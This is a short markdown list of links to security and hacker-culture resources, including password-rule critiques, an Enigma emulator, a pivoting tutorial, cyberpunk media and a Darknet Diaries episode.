 - [Dumb Password Rules](https://github.com/dumb-password-rules/dumb-password-rules)
 - [Enigma I](https://enigma.lh.mk/), Navy M3/M4 [Machine Emulator](https://github.com/lubeskih/enigma-emulator).
 - [FYI, I'm going to drive home on Florida's Turnpike with a code that QR-enabled license plate readers will log in their ASCII databases ... which could trigger #antivirus software to QUARANTINE those databases](https://twitter.com/vmyths/status/1212201412068818944) by Rob Rosenberger.
-- (pt-br)[pivoting](https://diegoalbuquerque.github.io/pivoting.html) [offensivetools](https://github.com/diegoalbuquerque/offensivetools)
 - [Posters, drawings...](https://github.com/corkami/pics)
 - ["Other good cyberpunk media to stream free on Tubi: Akira https://t.co/zNFOXzkdMP Ghost in the Shell https://t.co/ayGKJsGXsf Jin-Roh https://t.co/V6KUA0icSc Ergo Proxy https://t.co/uQv9WNGnHT AD Police https://t.co/UNBioD26MB Chappie https://t.co/YmLabtxk4z"](https://twitter.com/hackermaderas/status/1328153549411414018)
 - [THE BEIRUT BANK JOB](https://darknetdiaries.com/episode/6/)
